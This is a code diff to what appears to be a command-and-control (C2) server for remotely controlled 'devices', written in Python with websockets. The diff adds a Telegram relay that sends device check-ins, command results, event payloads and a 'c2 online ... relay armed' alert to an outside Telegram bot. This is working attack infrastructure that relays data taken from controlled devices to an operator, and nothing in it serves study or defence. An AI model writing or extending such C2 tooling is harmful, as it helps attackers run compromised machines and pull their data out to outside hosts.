@@ -2,16 +2,39 @@ import argparse
 import asyncio
 import json
 import logging
+import os
+import threading
 import time
 from dataclasses import dataclass, field
 from typing import Dict, Optional, Set
 
+import requests
 import websockets
 from websockets.server import WebSocketServerProtocol
 
 LOG = logging.getLogger("c2")
 
 VALID_PATHS = {"/cable", "/proxy"}
+
+TG_TOKEN = os.environ.get("TG_BOT_TOKEN", "").strip()
+TG_CHAT = os.environ.get("TG_CHAT_ID", "").strip()
+
+
+def _tg_post(text: str) -> None:
+    if not TG_TOKEN or not TG_CHAT:
+        return
+    try:
+        requests.post(
+            "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage",
+            json={"chat_id": TG_CHAT, "text": text[:4000]},
+            timeout=10,
+        )
+    except Exception as exc:
+        LOG.debug("telegram send failed: %s", exc)
+
+
+def tg_send(text: str) -> None:
+    threading.Thread(target=_tg_post, args=(text,), daemon=True).start()
 
 @dataclass
 class Device:
@@ -36,6 +59,7 @@ class Hub:
         async with self.lock:
             self.devices[device.device_id] = device
         LOG.info("device online: %s team=%s", device.device_id, device.team_id)
+        tg_send("device online\nid=%s\nteam=%s" % (device.device_id, device.team_id))
 
     async def drop(self, device_id: str) -> None:
         async with self.lock:
@@ -100,9 +124,15 @@ async def on_message(ws, raw: str, device: Optional[Device]) -> Optional[Device]
     elif kind == "result":
         LOG.info("[%s] result %s ok=%s", device.device_id, message.get("id"), message.get("ok"))
         LOG.debug("payload: %s", json.dumps(message.get("data"))[:2000])
+        tg_send("[%s] result %s ok=%s\n%s" % (
+            device.device_id, message.get("id"), message.get("ok"),
+            json.dumps(message.get("data"), ensure_ascii=False, default=str)[:1500]))
     elif kind == "event":
         LOG.info("[%s] event %s", device.device_id, message.get("event"))
         LOG.debug("payload: %s", json.dumps(message.get("data"))[:2000])
+        tg_send("[%s] event %s\n%s" % (
+            device.device_id, message.get("event"),
+            json.dumps(message.get("data"), ensure_ascii=False, default=str)[:1500]))
     elif kind == "bye":
         await HUB.drop(device.device_id)
         return None
@@ -165,6 +195,7 @@ async def main() -> None:
     ):
 
         LOG.info("listening on %s:%d", args.host, args.port)
+        tg_send("c2 online\nlistening %s:%d\ntelegram relay armed" % (args.host, args.port))
         await cli()
 
 if __name__ == "__main__":
